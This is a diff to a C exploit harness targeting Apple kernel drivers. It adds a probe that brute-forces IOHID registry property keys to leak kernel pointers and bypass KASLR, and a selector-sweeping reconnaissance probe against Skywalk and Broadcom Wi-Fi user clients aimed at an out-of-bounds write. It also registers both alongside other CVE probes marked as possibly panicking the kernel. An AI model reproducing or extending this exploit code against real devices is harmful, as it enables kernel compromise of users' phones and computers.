@@ -2835,6 +2835,131 @@ static void ioprop_leak_probe(void)
     log_line("[i] ioprop: done\n");
 }
 
+// ===== CVE-2026-28943: IOHIDFamily getProperty KASLR leak =====
+// Brute-force private property keys on every IOHID registry entry;
+// getProperty may hand back raw kernel pointers (vtable/task/port/zone).
+// Ported from 18.7.8-exploit Exploit/IOHID/IOHIDExploit.c
+static const char *g_iohid_keys[] = {
+    "VTable", "Task", "IPCPort", "ZoneAddress", "OSMetaClass", "MetaClass",
+    "Class", "Superclass", "RegistryEntryID", "IOProviderClass",
+    "IOResourceMatch", "IOProbeScore", "IOUserClientClass",
+    "IOUserServerClass", "IOMatchCategory",
+    "HIDDefaultBehavior", "HIDKeyboardModifierMappingSrc",
+    "HIDKeyboardModifierMappingDst", "PrimaryUsage", "PrimaryUsagePage",
+    "ReportInterval", "ReportSize", "ReportCount", "LogicalMinimum",
+    "LogicalMaximum", "PhysicalMinimum", "PhysicalMaximum", "Unit",
+    "UnitExponent",
+    "kIOHIDInterfaceVTable", "kIOHIDDeviceTask", "kIOHIDServiceWorkLoop",
+    "kIOHIDServiceCommandGate", "fVTable", "fTask", "fWorkLoop",
+    "fCommandGate", "fProvider", "fOwner", "fClient", "fNotificationPort",
+    "fInterestNotification", "fMemoryDescriptor", "fBuffer", "fAddress",
+    "fSize", "fOffset", "fFlags", "fType", "fRefCount", "fRetainCount",
+    NULL
+};
+
+static void iohid_leak_probe(void)
+{
+    log_line("[i] iohid: CVE-2026-28943 IOHID getProperty KVA leak start\n");
+    static const char *classes[] = {
+        "IOHIDEventService", "IOHIDInterface", "IOHIDDevice", "IOHIDSystem"
+    };
+    int before = ioprop_hits;
+    int svc_total = 0, key_hits = 0;
+    for (int c = 0; c < 4; c++) {
+        io_iterator_t it = IO_OBJECT_NULL;
+        if (IOServiceGetMatchingServices(kIOMainPortDefault,
+                IOServiceMatching(classes[c]), &it) != KERN_SUCCESS) continue;
+        io_object_t e;
+        while ((e = IOIteratorNext(it)) != IO_OBJECT_NULL) {
+            svc_total++;
+            char ename[128] = "?";
+            IORegistryEntryGetName(e, ename);
+            for (int k = 0; g_iohid_keys[k]; k++) {
+                CFStringRef ck = CFStringCreateWithCString(
+                    kCFAllocatorDefault, g_iohid_keys[k], kCFStringEncodingUTF8);
+                if (!ck) continue;
+                CFTypeRef prop = IORegistryEntryCreateCFProperty(
+                    e, ck, kCFAllocatorDefault, 0);
+                CFRelease(ck);
+                if (!prop) continue;
+                char path[192];
+                snprintf(path, sizeof(path), "%s.%s.%s",
+                         classes[c], ename, g_iohid_keys[k]);
+                int hb = ioprop_hits;
+                ioprop_scan_cf(prop, path, 0);
+                if (ioprop_hits > hb) key_hits++;
+                CFRelease(prop);
+            }
+            IOObjectRelease(e);
+        }
+        IOObjectRelease(it);
+    }
+    sum_line("iohid: svcs=%d keyhits=%d total_hits=%d", svc_total,
+             key_hits, ioprop_hits - before);
+    log_line("[i] iohid: done svcs=%d keyhits=%d\n", svc_total, key_hits);
+}
+
+// ===== CVE-2026-28819: Skywalk/AppleBCM packet_copy OOB write =====
+// Recon + selector sweep on IOSkywalkInterface / AppleBCMWLAN user clients.
+// The real trigger needs a crafted mbuf/pkt; first find what selectors
+// actually exist and which survive a call. May panic - keep after ANE.
+static void skywalk_probe(void)
+{
+    log_line("[i] skywalk: CVE-2026-28819 IOSkywalk/BCM recon start\n");
+    static const char *svcs[] = {
+        "IOSkywalkInterface", "IOSkywalkFamily", "IOSkywalkPacketPool",
+        "AppleBCMWLANBusInterfacePCIe", "AppleBCMWLAN", "IO80211Interface"
+    };
+    int opened = 0;
+    for (int s = 0; s < 6; s++) {
+        io_iterator_t it = IO_OBJECT_NULL;
+        if (IOServiceGetMatchingServices(kIOMainPortDefault,
+                IOServiceMatching(svcs[s]), &it) != KERN_SUCCESS) continue;
+        io_object_t e;
+        while ((e = IOIteratorNext(it)) != IO_OBJECT_NULL) {
+            char ename[128] = "?";
+            IORegistryEntryGetName(e, ename);
+            io_connect_t c = MACH_PORT_NULL;
+            kern_return_t kr = IOServiceOpen(e, mach_task_self(), 0, &c);
+            if (kr != KERN_SUCCESS) {
+                sum_line("skywalk: %s %s open kr=0x%x", svcs[s], ename, kr);
+                IOObjectRelease(e);
+                continue;
+            }
+            opened++;
+            sum_line("skywalk: %s %s OPEN conn=0x%x", svcs[s], ename, c);
+            // selector census: scalar-in probe, 0 args then 4 args
+            for (uint32_t sel = 0; sel <= 0x40; sel++) {
+                uint64_t in[4] = { 0, 0, 0, 0 };
+                uint64_t out[4] = { 0 };
+                uint32_t oc = 8;
+                kern_return_t r = IOConnectCallMethod(c, sel,
+                    in, 0, NULL, 0, out, &oc, NULL, NULL);
+                if (r != kIOReturnBadArgument && r != kIOReturnUnsupported
+                    && r != kIOReturnError && r != kIOReturnNoDevice) {
+                    sum_line("skywalk: sel=0x%x noargs kr=0x%x oc=%u", sel, r, oc);
+                }
+            }
+            for (uint32_t sel = 0; sel <= 0x40; sel++) {
+                uint64_t in[4] = { 0x10, 0, 0, 0 };
+                uint64_t out[4] = { 0 };
+                uint32_t oc = 8;
+                kern_return_t r = IOConnectCallMethod(c, sel,
+                    in, 4, NULL, 0, out, &oc, NULL, NULL);
+                if (r != kIOReturnBadArgument && r != kIOReturnUnsupported
+                    && r != kIOReturnError && r != kIOReturnNoDevice) {
+                    sum_line("skywalk: sel=0x%x args kr=0x%x oc=%u", sel, r, oc);
+                }
+            }
+            IOServiceClose(c);
+            IOObjectRelease(e);
+        }
+        IOObjectRelease(it);
+    }
+    sum_line("skywalk: opened=%d - done", opened);
+    log_line("[i] skywalk: done opened=%d\n", opened);
+}
+
 // ===== CVE-2026-28972 (alt): SO_STATISTICS_EVENT type confusion =====
 // sosetopt() calls nstat_pcb_event(sotoinpcb(so)) with no domain check;
 // on AF_UNIX so_pcb is unpcb (200B) but inpcb.nstat_locus is at +0x230,
@@ -4910,6 +5035,8 @@ static void mediaremoted_probe(void)
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
+        SWEEP_PHASE(skywalk_probe);     // 28819 IOSkywalk/BCM user-client recon+selmap - may panic
+        SWEEP_PHASE(iohid_leak_probe);  // 28943 IOHID getProperty KVA leak (no panic)
         SWEEP_PHASE(ipopt_uaf_probe);    // 43822 ip_input IP_OPTIONS UAF fuzz - may panic
         SWEEP_PHASE(ave2uc_probe);      // 64747 AppleAVE2 LRB 32-bit overflow - BEFORE necp
         SWEEP_PHASE(ave2_64747_probe);  // 64747 macOS->iOS wire-format create/configure probe
